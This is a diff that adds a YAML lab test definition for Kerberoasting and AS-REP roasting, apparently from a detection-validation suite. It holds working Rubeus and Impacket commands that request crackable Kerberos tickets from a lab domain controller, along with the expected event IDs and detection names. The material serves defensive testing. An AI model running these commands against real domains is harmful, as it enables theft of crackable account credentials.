@@ -1,0 +1,33 @@
+id: ADLAB-001
+name: Kerberoasting and AS-REP Roasting
+technique: T1558.003
+secondary_techniques:
+  - T1558.004
+tactic: credential-access
+tool: Rubeus / Impacket GetUserSPNs.py + GetNPUsers.py
+objective: Request crackable Kerberos service tickets (RC4) and AS-REP responses for lab user accounts, then validate that the detections fire on the domain controller.
+destructive: false
+commands:
+  - runner: powershell
+    command: .\Rubeus.exe kerberoast /outfile:C:\Temp\kerberoast.txt /nowrap
+  - runner: powershell
+    command: .\Rubeus.exe asreproast /format:hashcat /outfile:C:\Temp\asrep.txt
+  - runner: bash
+    command: GetUserSPNs.py adlab.local/labuser:'LabPassword123!' -dc-ip 10.10.10.10 -request -outputfile kerberoast.txt
+  - runner: bash
+    command: GetNPUsers.py adlab.local/ -dc-ip 10.10.10.10 -usersfile users.txt -format hashcat -outputfile asrep.txt
+expected_telemetry:
+  - source: Windows Security
+    event_id: 4769
+    notes: TGS request with TicketEncryptionType 0x17 (RC4) for a user account SPN
+  - source: Windows Security
+    event_id: 4768
+    notes: AS-REQ with PreAuthType 0 (pre-authentication disabled)
+detections:
+  - kerberoasting_rc4_tgs
+  - asrep_roasting_preauth_disabled
+cleanup:
+  - Delete C:\Temp\kerberoast.txt and C:\Temp\asrep.txt on the attacker host
+references:
+  - https://attack.mitre.org/techniques/T1558/003/
+  - https://attack.mitre.org/techniques/T1558/004/
